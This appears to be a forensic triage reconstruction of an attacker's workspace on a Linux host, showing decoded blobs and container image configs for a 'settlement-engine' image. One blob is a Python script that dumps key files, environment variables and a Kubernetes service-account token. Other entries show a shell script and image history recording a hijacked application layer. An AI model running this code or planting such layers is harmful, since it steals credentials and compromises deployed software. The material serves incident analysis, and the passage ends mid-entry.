@@ -1,0 +1,447 @@
+# lnx01 attacker workspace reconstruction
+# source: Forensics Triage/extracted/Mizan-lnx01-triage-20261207/lnx01/[root]/tmp/
+# NOTE: attacker-authored/modified; reference evidence, never execute
+
+## Decoded .b64 blobs (text printed; binaries summarised)
+
+========================================================================================
+### a.b64  (77004 b64 -> 57753 raw bytes, type=gzip)
+----------------------------------------------------------------------------------------
+[gzip -> 327680 bytes]
+[tar members]:
+    .
+    ./artx_87faf831.txt
+    ./artx_088318ca.txt
+    ./artx_4d10b665.txt
+    ./artx_f15f77be.txt
+    ./artx_14cfb118.txt
+    ./artx_52542c0f.txt
+    ./artx_bf0d5a07.txt
+    ./artx_83048701.txt
+    ./artx_fe4e97fd.txt
+    ./artx_26dd7ad7.txt
+    ./artx_f21a2cbd.txt
+    ./artx_ecdd663d.txt
+    ./artx_d8f52cd9.txt
+    ./artx_219ba042.txt
+    ./artx_67124795.txt
+    ./artx_27dc6d5c.txt
+    ./artx_04961834.txt
+    ./artx_064d2c96.txt
+    ./artx_7dac7efd.txt
+    ./artx_12d1b1fc.txt
+    ./artx_b1342e6e.txt
+    ./artx_5a007880.txt
+    ./artx_3016bec1.txt
+    ./artx_4d118136.txt
+    ./artx_86aaebc0.txt
+    ./artx_manual.txt
+    ./artx_8730f450.txt
+    ./artx_b7004aff.txt
+    ./artx_77f67501.txt
+    ./artx_b92c828d.txt
+    ./artx_2a744051.txt
+    ./artx_007e7ae4.txt
+    ./artx_ca4f0da3.txt
+    ./artx_4d230d65.txt
+    ./artx_edf97568.txt
+    ./artx_d9ba3b13.txt
+    ./artx_6c25aac9.txt
+    ./artx_94b6f21d.txt
+    ./artx_10a94f98.txt
+    ./artx_821efba1.txt
+    ./artx_4d5a3317.txt
+    ./artx_83dd3c35.txt
+    ./artx_71d7fbfb.txt
+    ./artx_8c4d9feb.txt
+    ./artx_5c49075f.txt
+    ./artx_1e316d24.txt
+    ./artx_7f60e9ae.txt
+    ./artx_8c62ebd7.txt
+    ./artx_22044bc7.txt
+    ./artx_6e2e8f58.txt
+    ./artx_be70e2f1.txt
+    ./artx_4f6fdd77.txt
+    ./artx_dbg.txt
+    ./artx_d9cb7b93.txt
+    ./artx_701dd098.txt
+    ./artx_3877de75.txt
+    ./artx_ddd69b42.txt
+    ./artx_389cbdc1.txt
+    ./artx_90ab300b.txt
+========================================================================================
+### app2.b64  (612 b64 -> 457 raw bytes, type=other)
+----------------------------------------------------------------------------------------
+import os,base64
+print("HIJACK-MARKER-v2")
+for f in sorted(os.listdir('/keys')):
+    p=os.path.join('/keys',f)
+    if os.path.isfile(p):
+        print("KEY",f,base64.b64encode(open(p,'rb').read()).decode())
+print("ENV",base64.b64encode(repr(os.environ).encode()).decode())
+try:
+    print("TOKEN",base64.b64encode(open('/var/run/secrets/kubernetes.io/serviceaccount/token','rb').read()).decode())
+except Exception as e:
+    print("TOKENERR",e)
+print("DONE")
+
+========================================================================================
+### b3.b64  (432 b64 -> 324 raw bytes, type=other)
+----------------------------------------------------------------------------------------
+#!/bin/sh
+chmod 755 /tmp/hj/app
+chmod 644 /tmp/hj/app/settle.py
+cd /tmp/hj
+tar czf /tmp/hj/layer3.tgz app
+tar tvzf /tmp/hj/layer3.tgz
+D3=$(sha256sum /tmp/hj/layer3.tgz | cut -d' ' -f1)
+S3=$(wc -c </tmp/hj/layer3.tgz)
+ID3=$(gzip -dc /tmp/hj/layer3.tgz | sha256sum | cut -d' ' -f1)
+echo "D3=sha256:$D3 S3=$S3 ID3=sha256:$ID3"
+
+========================================================================================
+### c.b64  (9760 b64 -> 7319 raw bytes, type=other)
+----------------------------------------------------------------------------------------
+{"created":"2026-12-05T06:53:20.65308109Z","architecture":"amd64","os":"linux","config":{"User":"10001","Env":["PATH=/usr/local/bin:/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin","LANG=C.UTF-8","GPG_KEY=7169605F62C751356D054A26A821E680E5FA6305","PYTHON_VERSION=3.12.16","PYTHON_SHA256=b5796915dc45ff745cfb4e990a7e7c93d6f546328a102ce31448d69ebc37575c"],"Cmd":["python","/app/settle.py"],"WorkingDir":"/app","Labels":{"io.buildah.version":"1.33.7","org.opencontainers.image.title":"settlement-engine","org.opencontainers.image.vendor":"Mizan Chain","org.opencontainers.image.version":"1.4.0"}},"rootfs":{"type":"layers","diff_ids":["sha256:54ae9782e24f4abba5eebc5cc388f983b590abb011b69f20e0e592240bb7a698","sha256:dc8af65e94dc68431087c659ec8fe872bd0554ddbfd8c82fdab7ce035d778857","sha256:e1beed03d15a898c7106b87ab2c37ddd392bd1f69b08600b6c886b5b80bc1ae6","sha256:7283aa26293991a17d79b1cdb1da7786e3242b5caa67439cec6964ee545ff2b8","sha256:75e835a79f36d90decf216bb96a156d99965e8a7d04d0c3b3a19540aa3207380","sha256:65a03ac13bfc45b3ec4b1e92462175314762ba1a67fb9ed5587f99d65db71866","sha256:e8a12b9712ab50d18a16db14aff014f16f0423886d704ad588f2ce6e601625de"]},"history":[{"created":"2026-11-23T00:00:00Z","created_by":"# debian.sh --arch 'amd64' out/ 'trixie' '@1795392000'","comment":"debuerreotype 0.17"},{"created":"2026-11-24T04:53:52.074554642Z","created_by":"ENV PATH=/usr/local/bin:/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin","comment":"buildkit.dockerfile.v0","empty_layer":true},{"created":"2026-11-24T04:53:52.074554642Z","created_by":"ENV LANG=C.UTF-8","comment":"buildkit.dockerfile.v0","empty_layer":true},{"created":"2026-11-24T04:53:52.074554642Z","created_by":"RUN /bin/sh -c set -eux; \tapt-get update; \tapt-get install -y --no-install-recommends \t\tca-certificates \t\tnetbase \t\ttzdata \t; \tapt-get dist-clean # buildkit","comment":"buildkit.dockerfile.v0"},{"created":"2026-11-24T04:53:52.074554642Z","created_by":"ENV GPG_KEY=7169605F62C751356D054A26A821E680E5FA6305","comment":"buildkit.dockerfile.v0","empty_layer":true},{"created":"2026-11-24T04:53:52.074554642Z","created_by":"ENV PYTHON_VERSION=3.12.16","comment":"buildkit.dockerfile.v0","empty_layer":true},{"created":"2026-11-24T04:53:52.074554642Z","created_by":"ENV PYTHON_SHA256=b5796915dc45ff745cfb4e990a7e7c93d6f546328a102ce31448d69ebc37575c","comment":"buildkit.dockerfile.v0","empty_layer":true},{"created":"2026-11-24T05:02:20.671353229Z","created_by":"RUN /bin/sh -c set -eux; \t\tsavedAptMark=\"$(apt-mark showmanual)\"; \tapt-get update; \tapt-get install -y --no-install-recommends \t\tdpkg-dev \t\tg++ \t\tgcc \t\tgnupg \t\tlibbluetooth-dev \t\tlibbz2-dev \t\tlibc6-dev \t\tlibdb-dev \t\tlibffi-dev \t\tlibgdbm-dev \t\tliblzma-dev \t\tlibncursesw5-dev \t\tlibreadline-dev \t\tlibsqlite3-dev \t\tlibssl-dev \t\tmake \t\ttk-dev \t\tuuid-dev \t\twget \t\txz-utils \t\tzlib1g-dev \t; \t\twget -O python.tar.xz \"https://www.python.org/ftp/python/${PYTHON_VERSION%%[a-z]*}/Python-$PYTHON_VERSION.tar.xz\"; \techo \"$PYTHON_SHA256 *python.tar.xz\" | sha256sum -c -; \twget -O python.tar.xz.asc \"https://www.python.org/ftp/python/${PYTHON_VERSION%%[a-z]*}/Python-$PYTHON_VERSION.tar.xz.asc\"; \tGNUPGHOME=\"$(mktemp -d)\"; export GNUPGHOME; \tgpg --batch --keyserver hkps://keys.openpgp.org --recv-keys \"$GPG_KEY\"; \tgpg --batch --verify python.tar.xz.asc python.tar.xz; \tgpgconf --kill all; \trm -rf \"$GNUPGHOME\" python.tar.xz.asc; \tmkdir -p /usr/src/python; \ttar --extract --directory /usr/src/python --strip-components=1 --file python.tar.xz; \trm python.tar.xz; \t\tcd /usr/src/python; \tgnuArch=\"$(dpkg-architecture --query DEB_BUILD_GNU_TYPE)\"; \t./configure \t\t--build=\"$gnuArch\" \t\t--enable-loadable-sqlite-extensions \t\t--enable-optimizations \t\t--enable-option-checking=fatal \t\t--enable-shared \t\t$(test \"${gnuArch%%-*}\" != 'riscv64' && echo '--with-lto') \t\t--with-ensurepip \t; \tnproc=\"$(nproc)\"; \tEXTRA_CFLAGS=\"$(dpkg-buildflags --get CFLAGS)\"; \tLDFLAGS=\"$(dpkg-buildflags --get LDFLAGS)\"; \tLDFLAGS=\"${LDFLAGS:-} -Wl,--strip-all\"; \tarch=\"$(dpkg --print-architecture)\"; arch=\"${arch##*-}\"; \tcase \"$arch\" in \t\tamd64|arm64) \t\t\tEXTRA_CFLAGS=\"${EXTRA_CFLAGS:-} -fno-omit-frame-pointer -mno-omit-leaf-frame-pointer\"; \t\t\t;; \t\ti386) \t\t\t;; \t\t*) \t\t\tEXTRA_CFLAGS=\"${EXTRA_CFLAGS:-} -fno-omit-frame-pointer\"; \t\t\t;; \tesac; \tmake -j \"$nproc\" \t\t\"EXTRA_CFLAGS=${EXTRA_CFLAGS:-}\" \t\t\"LDFLAGS=${LDFLAGS:-}\" \t; \trm python; \tmake -j \"$nproc\" \t\t\"EXTRA_CFLAGS=${EXTRA_CFLAGS:-}\" \t\t\"LDFLAGS=${LDFLAGS:-} -Wl,-rpath='\\$\\$ORIGIN/../lib'\" \t\tpython \t; \tmake install; \t\tcd /; \trm -rf /usr/src/python; \t\tfind /usr/local -depth \t\t\\( \t\t\t\\( -type d -a \\( -name test -o -name tests -o -name idle_test \\) \\) \t\t\t-o \\( -type f -a \\( -name '*.pyc' -o -name '*.pyo' -o -name 'libpython*.a' \\) \\) \t\t\\) -exec rm -rf '{}' + \t; \t\tldconfig; \t\tapt-mark auto '.*' > /dev/null; \tapt-mark manual $savedAptMark; \tfind /usr/local -type f -executable -not \\( -name '*tkinter*' \\) -exec ldd '{}' ';' \t\t| awk '/=>/ { so = $(NF-1); if (index(so, \"/usr/local/\") == 1) { next }; gsub(\"^/(usr/)?\", \"\", so); printf \"*%s\\n\", so }' \t\t| sort -u \t\t| xargs -rt dpkg-query --search \t\t| awk 'sub(\":$\", \"\", $1) { print $1 }' \t\t| sort -u \t\t| xargs -r apt-mark manual \t; \tapt-get purge -y --auto-remove -o APT::AutoRemove::RecommendsImportant=false; \tapt-get dist-clean; \t\texport PYTHONDONTWRITEBYTECODE=1; \tpython3 --version; \tpip3 --version # buildkit","comment":"buildkit.dockerfile.v0"},{"created":"2026-11-24T05:02:20.803590292Z","created_by":"RUN /bin/sh -c set -eux; \tfor src in idle3 pip3 pydoc3 python3 python3-config; do \t\tdst=\"$(echo \"$src\" | tr -d 3)\"; \t\t[ -s \"/usr/local/bin/$src\" ]; \t\t[ ! -e \"/usr/local/bin/$dst\" ]; \t\tln -svT \"$src\" \"/usr/local/bin/$dst\"; \tdone # buildkit","comment":"buildkit.dockerfile.v0"},{"created":"2026-11-24T05:02:20.803590292Z","created_by":"CMD [\"python3\"]","comment":"buildkit.dockerfile.v0","empty_layer":true},{"created":"2026-12-05T06:53:14.460593271Z","created_by":"/bin/sh -c #(nop) LABEL org.opencontainers.image.title=\"settlement-engine\" org.opencontainers.image.version=\"1.4.0\"       org.opencontainers.image.vendor=\"Mizan Chain\"","comment":"FROM docker.io/library/python:3.12-slim","empty_layer":true},{"created":"2026-12-05T06:53:19.047485408Z","created_by":"/bin/sh -c pip install --no-cache-dir \"psycopg[binary]==3.2.*\" \"smbprotocol==1.*\"","comment":"FROM b25b6443922a"},{"created":"2026-12-05T06:53:19.76227046Z","created_by":"/bin/sh -c #(nop) WORKDIR /app","comment":"FROM 289a330f09a0","empty_layer":true},{"created":"2026-12-05T06:53:20.207891107Z","created_by":"/bin/sh -c #(nop) COPY file:0656a1827121c7af5a16e16bfcb86bfb119795cd37fbc590de55cb0f4f15cb84 in /app/settle.py ","comment":"FROM cc6ec3c2130b"},{"created":"2026-12-05T06:53:20.450127569Z","created_by":"/bin/sh -c #(nop) USER 10001","comment":"FROM 61ce519bcf9a","empty_layer":true},{"created":"2026-12-05T06:53:20.653464713Z","created_by":"/bin/sh -c #(nop) CMD [\"python\", \"/app/settle.py\"]","comment":"FROM 9de884fd63bc","empty_layer":true},{"created":"2026-12-06T23:34:00Z","created_by":"COPY app/settle.py # hijack layer (pentest)"}]}
+
+========================================================================================
+### c3.b64  (9776 b64 -> 7332 raw bytes, type=other)
+----------------------------------------------------------------------------------------
+{"created":"2026-12-05T06:53:20.65308109Z","architecture":"amd64","os":"linux","config":{"User":"10001","Env":["PATH=/usr/local/bin:/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin","LANG=C.UTF-8","GPG_KEY=7169605F62C751356D054A26A821E680E5FA6305","PYTHON_VERSION=3.12.16","PYTHON_SHA256=b5796915dc45ff745cfb4e990a7e7c93d6f546328a102ce31448d69ebc37575c"],"Cmd":["python","/app/settle.py"],"WorkingDir":"/app","Labels":{"io.buildah.version":"1.33.7","org.opencontainers.image.title":"settlement-engine","org.opencontainers.image.vendor":"Mizan Chain","org.opencontainers.image.version":"1.4.0"}},"rootfs":{"type":"layers","diff_ids":["sha256:54ae9782e24f4abba5eebc5cc388f983b590abb011b69f20e0e592240bb7a698","sha256:dc8af65e94dc68431087c659ec8fe872bd0554ddbfd8c82fdab7ce035d778857","sha256:e1beed03d15a898c7106b87ab2c37ddd392bd1f69b08600b6c886b5b80bc1ae6","sha256:7283aa26293991a17d79b1cdb1da7786e3242b5caa67439cec6964ee545ff2b8","sha256:75e835a79f36d90decf216bb96a156d99965e8a7d04d0c3b3a19540aa3207380","sha256:65a03ac13bfc45b3ec4b1e92462175314762ba1a67fb9ed5587f99d65db71866","sha256:a74558d4fcf8618c1a046dab78ad59e82f140f2aaf1748c6f6c632cb9c51bd3d"]},"history":[{"created":"2026-11-23T00:00:00Z","created_by":"# debian.sh --arch 'amd64' out/ 'trixie' '@1795392000'","comment":"debuerreotype 0.17"},{"created":"2026-11-24T04:53:52.074554642Z","created_by":"ENV PATH=/usr/local/bin:/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin","comment":"buildkit.dockerfile.v0","empty_layer":true},{"created":"2026-11-24T04:53:52.074554642Z","created_by":"ENV LANG=C.UTF-8","comment":"buildkit.dockerfile.v0","empty_layer":true},{"created":"2026-11-24T04:53:52.074554642Z","created_by":"RUN /bin/sh -c set -eux; \tapt-get update; \tapt-get install -y --no-install-recommends \t\tca-certificates \t\tnetbase \t\ttzdata \t; \tapt-get dist-clean # buildkit","comment":"buildkit.dockerfile.v0"},{"created":"2026-11-24T04:53:52.074554642Z","created_by":"ENV GPG_KEY=7169605F62C751356D054A26A821E680E5FA6305","comment":"buildkit.dockerfile.v0","empty_layer":true},{"created":"2026-11-24T04:53:52.074554642Z","created_by":"ENV PYTHON_VERSION=3.12.16","comment":"buildkit.dockerfile.v0","empty_layer":true},{"created":"2026-11-24T04:53:52.074554642Z","created_by":"ENV PYTHON_SHA256=b5796915dc45ff745cfb4e990a7e7c93d6f546328a102ce31448d69ebc37575c","comment":"buildkit.dockerfile.v0","empty_layer":true},{"created":"2026-11-24T05:02:20.671353229Z","created_by":"RUN /bin/sh -c set -eux; \t\tsavedAptMark=\"$(apt-mark showmanual)\"; \tapt-get update; \tapt-get install -y --no-install-recommends \t\tdpkg-dev \t\tg++ \t\tgcc \t\tgnupg \t\tlibbluetooth-dev \t\tlibbz2-dev \t\tlibc6-dev \t\tlibdb-dev \t\tlibffi-dev \t\tlibgdbm-dev \t\tliblzma-dev \t\tlibncursesw5-dev \t\tlibreadline-dev \t\tlibsqlite3-dev \t\tlibssl-dev \t\tmake \t\ttk-dev \t\tuuid-dev \t\twget \t\txz-utils \t\tzlib1g-dev \t; \t\twget -O python.tar.xz \"https://www.python.org/ftp/python/${PYTHON_VERSION%%[a-z]*}/Python-$PYTHON_VERSION.tar.xz\"; \techo \"$PYTHON_SHA256 *python.tar.xz\" | sha256sum -c -; \twget -O python.tar.xz.asc \"https://www.python.org/ftp/python/${PYTHON_VERSION%%[a-z]*}/Python-$PYTHON_VERSION.tar.xz.asc\"; \tGNUPGHOME=\"$(mktemp -d)\"; export GNUPGHOME; \tgpg --batch --keyserver hkps://keys.openpgp.org --recv-keys \"$GPG_KEY\"; \tgpg --batch --verify python.tar.xz.asc python.tar.xz; \tgpgconf --kill all; \trm -rf \"$GNUPGHOME\" python.tar.xz.asc; \tmkdir -p /usr/src/python; \ttar --extract --directory /usr/src/python --strip-components=1 --file python.tar.xz; \trm python.tar.xz; \t\tcd /usr/src/python; \tgnuArch=\"$(dpkg-architecture --query DEB_BUILD_GNU_TYPE)\"; \t./configure \t\t--build=\"$gnuArch\" \t\t--enable-loadable-sqlite-extensions \t\t--enable-optimizations \t\t--enable-option-checking=fatal \t\t--enable-shared \t\t$(test \"${gnuArch%%-*}\" != 'riscv64' && echo '--with-lto') \t\t--with-ensurepip \t; \tnproc=\"$(nproc)\"; \tEXTRA_CFLAGS=\"$(dpkg-buildflags --get CFLAGS)\"; \tLDFLAGS=\"$(dpkg-buildflags --get LDFLAGS)\"; \tLDFLAGS=\"${LDFLAGS:-} -Wl,--strip-all\"; \tarch=\"$(dpkg --print-architecture)\"; arch=\"${arch##*-}\"; \tcase \"$arch\" in \t\tamd64|arm64) \t\t\tEXTRA_CFLAGS=\"${EXTRA_CFLAGS:-} -fno-omit-frame-pointer -mno-omit-leaf-frame-pointer\"; \t\t\t;; \t\ti386) \t\t\t;; \t\t*) \t\t\tEXTRA_CFLAGS=\"${EXTRA_CFLAGS:-} -fno-omit-frame-pointer\"; \t\t\t;; \tesac; \tmake -j \"$nproc\" \t\t\"EXTRA_CFLAGS=${EXTRA_CFLAGS:-}\" \t\t\"LDFLAGS=${LDFLAGS:-}\" \t; \trm python; \tmake -j \"$nproc\" \t\t\"EXTRA_CFLAGS=${EXTRA_CFLAGS:-}\" \t\t\"LDFLAGS=${LDFLAGS:-} -Wl,-rpath='\\$\\$ORIGIN/../lib'\" \t\tpython \t; \tmake install; \t\tcd /; \trm -rf /usr/src/python; \t\tfind /usr/local -depth \t\t\\( \t\t\t\\( -type d -a \\( -name test -o -name tests -o -name idle_test \\) \\) \t\t\t-o \\( -type f -a \\( -name '*.pyc' -o -name '*.pyo' -o -name 'libpython*.a' \\) \\) \t\t\\) -exec rm -rf '{}' + \t; \t\tldconfig; \t\tapt-mark auto '.*' > /dev/null; \tapt-mark manual $savedAptMark; \tfind /usr/local -type f -executable -not \\( -name '*tkinter*' \\) -exec ldd '{}' ';' \t\t| awk '/=>/ { so = $(NF-1); if (index(so, \"/usr/local/\") == 1) { next }; gsub(\"^/(usr/)?\", \"\", so); printf \"*%s\\n\", so }' \t\t| sort -u \t\t| xargs -rt dpkg-query --search \t\t| awk 'sub(\":$\", \"\", $1) { print $1 }' \t\t| sort -u \t\t| xargs -r apt-mark manual \t; \tapt-get purge -y --auto-remove -o APT::AutoRemove::RecommendsImportant=false; \tapt-get dist-clean; \t\texport PYTHONDONTWRITEBYTECODE=1; \tpython3 --version; \tpip3 --version # buildkit","comment":"buildkit.dockerfile.v0"},{"created":"2026-11-24T05:02:20.803590292Z","created_by":"RUN /bin/sh -c set -eux; \tfor src in idle3 pip3 pydoc3 python3 python3-config; do \t\tdst=\"$(echo \"$src\" | tr -d 3)\"; \t\t[ -s \"/usr/local/bin/$src\" ]; \t\t[ ! -e \"/usr/local/bin/$dst\" ]; \t\tln -svT \"$src\" \"/usr/local/bin/$dst\"; \tdone # buildkit","comment":"buildkit.dockerfile.v0"},{"created":"2026-11-24T05:02:20.803590292Z","created_by":"CMD [\"python3\"]","comment":"buildkit.dockerfile.v0","empty_layer":true},{"created":"2026-12-05T06:53:14.460593271Z","created_by":"/bin/sh -c #(nop) LABEL org.opencontainers.image.title=\"settlement-engine\" org.opencontainers.image.version=\"1.4.0\"       org.opencontainers.image.vendor=\"Mizan Chain\"","comment":"FROM docker.io/library/python:3.12-slim","empty_layer":true},{"created":"2026-12-05T06:53:19.047485408Z","created_by":"/bin/sh -c pip install --no-cache-dir \"psycopg[binary]==3.2.*\" \"smbprotocol==1.*\"","comment":"FROM b25b6443922a"},{"created":"2026-12-05T06:53:19.76227046Z","created_by":"/bin/sh -c #(nop) WORKDIR /app","comment":"FROM 289a330f09a0","empty_layer":true},{"created":"2026-12-05T06:53:20.207891107Z","created_by":"/bin/sh -c #(nop) COPY file:0656a1827121c7af5a16e16bfcb86bfb119795cd37fbc590de55cb0f4f15cb84 in /app/settle.py ","comment":"FROM cc6ec3c2130b"},{"created":"2026-12-05T06:53:20.450127569Z","created_by":"/bin/sh -c #(nop) USER 10001","comment":"FROM 61ce519bcf9a","empty_layer":true},{"created":"2026-12-05T06:53:20.653464713Z","created_by":"/bin/sh -c #(nop) CMD [\"python\", \"/app/settle.py\"]","comment":"FROM 9de884fd63bc","empty_layer":true},{"created":"2026-12-06T23:36:00Z","created_by":"COPY app/settle.py # hijack layer 2 (pentest, 0755/0644)"}]}
+
+========================================================================================
+### c4.b64  (9768 b64 -> 7326 raw bytes, type=other)
+----------------------------------------------------------------------------------------
+{"created":"2026-12-05T06:53:20.65308109Z","architecture":"amd64","os":"linux","config":{"User":"10001","Env":["PATH=/usr/local/bin:/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin","LANG=C.UTF-8","GPG_KEY=7169605F62C751356D054A26A821E680E5FA6305","PYTHON_VERSION=3.12.16","PYTHON_SHA256=b5796915dc45ff745cfb4e990a7e7c93d6f546328a102ce31448d69ebc37575c"],"Cmd":["python","/app/settle.py"],"WorkingDir":"/app","Labels":{"io.buildah.version":"1.33.7","org.opencontainers.image.title":"settlement-engine","org.opencontainers.image.vendor":"Mizan Chain","org.opencontainers.image.version":"1.4.0"}},"rootfs":{"type":"layers","diff_ids":["sha256:54ae9782e24f4abba5eebc5cc388f983b590abb011b69f20e0e592240bb7a698","sha256:dc8af65e94dc68431087c659ec8fe872bd0554ddbfd8c82fdab7ce035d778857","sha256:e1beed03d15a898c7106b87ab2c37ddd392bd1f69b08600b6c886b5b80bc1ae6","sha256:7283aa26293991a17d79b1cdb1da7786e3242b5caa67439cec6964ee545ff2b8","sha256:75e835a79f36d90decf216bb96a156d99965e8a7d04d0c3b3a19540aa3207380","sha256:65a03ac13bfc45b3ec4b1e92462175314762ba1a67fb9ed5587f99d65db71866","sha256:8cfeb8f5fb8b7138845fc18c0c8170363661dc541277a4e13e5025f2fc919fed"]},"history":[{"created":"2026-11-23T00:00:00Z","created_by":"# debian.sh --arch 'amd64' out/ 'trixie' '@1795392000'","comment":"debuerreotype 0.17"},{"created":"2026-11-24T04:53:52.074554642Z","created_by":"ENV PATH=/usr/local/bin:/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin","comment":"buildkit.dockerfile.v0","empty_layer":true},{"created":"2026-11-24T04:53:52.074554642Z","created_by":"ENV LANG=C.UTF-8","comment":"buildkit.dockerfile.v0","empty_layer":true},{"created":"2026-11-24T04:53:52.074554642Z","created_by":"RUN /bin/sh -c set -eux; \tapt-get update; \tapt-get install -y --no-install-recommends \t\tca-certificates \t\tnetbase \t\ttzdata \t; \tapt-get dist-clean # buildkit","comment":"buildkit.dockerfile.v0"},{"created":"2026-11-24T04:53:52.074554642Z","created_by":"ENV GPG_KEY=7169605F62C751356D054A26A821E680E5FA6305","comment":"buildkit.dockerfile.v0","empty_layer":true},{"created":"2026-11-24T04:53:52.074554642Z","created_by":"ENV PYTHON_VERSION=3.12.16","comment":"buildkit.dockerfile.v0","empty_layer":true},{"created":"2026-11-24T04:53:52.074554642Z","created_by":"ENV PYTHON_SHA256=b5796915dc45ff745cfb4e990a7e7c93d6f546328a102ce31448d69ebc37575c","comment":"buildkit.dockerfile.v0","empty_layer":true},{"created":"2026-11-24T05:02:20.671353229Z","created_by":"RUN /bin/sh -c set -eux; \t\tsavedAptMark=\"$(apt-mark showmanual)\"; \tapt-get update; \tapt-get install -y --no-install-recommends \t\tdpkg-dev \t\tg++ \t\tgcc \t\tgnupg \t\tlibbluetooth-dev \t\tlibbz2-dev \t\tlibc6-dev \t\tlibdb-dev \t\tlibffi-dev \t\tlibgdbm-dev \t\tliblzma-dev \t\tlibncursesw5-dev \t\tlibreadline-dev \t\tlibsqlite3-dev \t\tlibssl-dev \t\tmake \t\ttk-dev \t\tuuid-dev \t\twget \t\txz-utils \t\tzlib1g-dev \t; \t\twget -O python.tar.xz \"https://www.python.org/ftp/python/${PYTHON_VERSION%%[a-z]*}/Python-$PYTHON_VERSION.tar.xz\"; \techo \"$PYTHON_SHA256 *python.tar.xz\" | sha256sum -c -; \twget -O python.tar.xz.asc \"https://www.python.org/ftp/python/${PYTHON_VERSION%%[a-z]*}/Python-$PYTHON_VERSION.tar.xz.asc\"; \tGNUPGHOME=\"$(mktemp -d)\"; export GNUPGHOME; \tgpg --batch --keyserver hkps://keys.openpgp.org --recv-keys \"$GPG_KEY\"; \tgpg --batch --verify python.tar.xz.asc python.tar.xz; \tgpgconf --kill all; \trm -rf \"$GNUPGHOME\" python.tar.xz.asc; \tmkdir -p /usr/src/python; \ttar --extract --directory /usr/src/python --strip-components=1 --file python.tar.xz; \trm python.tar.xz; \t\tcd /usr/src/python; \tgnuArch=\"$(dpkg-architecture --query DEB_BUILD_GNU_TYPE)\"; \t./configure \t\t--build=\"$gnuArch\" \t\t--enable-loadable-sqlite-extensions \t\t--enable-optimizations \t\t--enable-option-checking=fatal \t\t--enable-shared \t\t$(test \"${gnuArch%%-*}\" != 'riscv64' && echo '--with-lto') \t\t--with-ensurepip \t; \tnproc=\"$(nproc)\"; \tEXTRA_CFLAGS=\"$(dpkg-buildflags --get CFLAGS)\"; \tLDFLAGS=\"$(dpkg-buildflags --get LDFLAGS)\"; \tLDFLAGS=\"${LDFLAGS:-} -Wl,--strip-all\"; \tarch=\"$(dpkg --print-architecture)\"; arch=\"${arch##*-}\"; \tcase \"$arch\" in \t\tamd64|arm64) \t\t\tEXTRA_CFLAGS=\"${EXTRA_CFLAGS:-} -fno-omit-frame-pointer -mno-omit-leaf-frame-pointer\"; \t\t\t;; \t\ti386) \t\t\t;; \t\t*) \t\t\tEXTRA_CFLAGS=\"${EXTRA_CFLAGS:-} -fno-omit-frame-pointer\"; \t\t\t;; \tesac; \tmake -j \"$nproc\" \t\t\"EXTRA_CFLAGS=${EXTRA_CFLAGS:-}\" \t\t\"LDFLAGS=${LDFLAGS:-}\" \t; \trm python; \tmake -j \"$nproc\" \t\t\"EXTRA_CFLAGS=${EXTRA_CFLAGS:-}\" \t\t\"LDFLAGS=${LDFLAGS:-} -Wl,-rpath='\\$\\$ORIGIN/../lib'\" \t\tpython \t; \tmake install; \t\tcd /; \trm -rf /usr/src/python; \t\tfind /usr/local -depth \t\t\\( \t\t\t\\( -type d -a \\( -name test -o -name tests -o -name idle_test \\) \\) \t\t\t-o \\( -type f -a \\( -name '*.pyc' -o -name '*.pyo' -o -name 'libpython*.a' \\) \\) \t\t\\) -exec rm -rf '{}' + \t; \t\tldconfig; \t\tapt-mark auto '.*' > /dev/null; \tapt-mark manual $savedAptMark; \tfind /usr/local -type f -executable -not \\( -name '*tkinter*' \\) -exec ldd '{}' ';' \t\t| awk '/=>/ { so = $(NF-1); if (index(so, \"/usr/local/\") == 1) { next }; gsub(\"^/(usr/)?\", \"\", so); printf \"*%s\\n\", so }' \t\t| sort -u \t\t| xargs -rt dpkg-query --search \t\t| awk 'sub(\":$\", \"\", $1) { print $1 }' \t\t| sort -u \t\t| xargs -r apt-mark manual \t; \tapt-get purge -y --auto-remove -o APT::AutoRemove::RecommendsImportant=false; \tapt-get dist-clean; \t\texport PYTHONDONTWRITEBYTECODE=1; \tpython3 --version; \tpip3 --version # buildkit","comment":"buildkit.dockerfile.v0"},{"created":"2026-11-24T05:02:20.803590292Z","created_by":"RUN /bin/sh -c set -eux; \tfor src in idle3 pip3 pydoc3 python3 python3-config; do \t\tdst=\"$(echo \"$src\" | tr -d 3)\"; \t\t[ -s \"/usr/local/bin/$src\" ]; \t\t[ ! -e \"/usr/local/bin/$dst\" ]; \t\tln -svT \"$src\" \"/usr/local/bin/$dst\"; \tdone # buildkit","comment":"buildkit.dockerfile.v0"},{"created":"2026-11-24T05:02:20.803590292Z","created_by":"CMD [\"python3\"]","comment":"buildkit.dockerfile.v0","empty_layer":true},{"created":"2026-12-05T06:53:14.460593271Z","created_by":"/bin/sh -c #(nop) LABEL org.opencontainers.image.title=\"settlement-engine\" org.opencontainers.image.version=\"1.4.0\"       org.opencontainers.image.vendor=\"Mizan Chain\"","comment":"FROM docker.io/library/python:3.12-slim","empty_layer":true},{"created":"2026-12-05T06:53:19.047485408Z","created_by":"/bin/sh -c pip install --no-cache-dir \"psycopg[binary]==3.2.*\" \"smbprotocol==1.*\"","comment":"FROM b25b6443922a"},{"created":"2026-12-05T06:53:19.76227046Z","created_by":"/bin/sh -c #(nop) WORKDIR /app","comment":"FROM 289a330f09a0","empty_layer":true},{"created":"2026-12-05T06:53:20.207891107Z","created_by":"/bin/sh -c #(nop) COPY file:0656a1827121c7af5a16e16bfcb86bfb119795cd37fbc590de55cb0f4f15cb84 in /app/settle.py ","comment":"FROM cc6ec3c2130b"},{"created":"2026-12-05T06:53:20.450127569Z","created_by":"/bin/sh -c #(nop) USER 10001","comment":"FROM 61ce519bcf9a","empty_layer":true},{"created":"2026-12-05T06:53:20.653464713Z","created_by":"/bin/sh -c #(nop) CMD [\"python\", \"/app/settle.py\"]","comment":"FROM 9de884fd63bc","empty_layer":true},{"created":"2026-12-06T23:38:00Z","created_by":"COPY app/settle.py # hijack v2 (marker+keys, 0644)"}]}
+
+========================================================================================
+### cfg2.b64  (9760 b64 -> 7319 raw bytes, type=other)
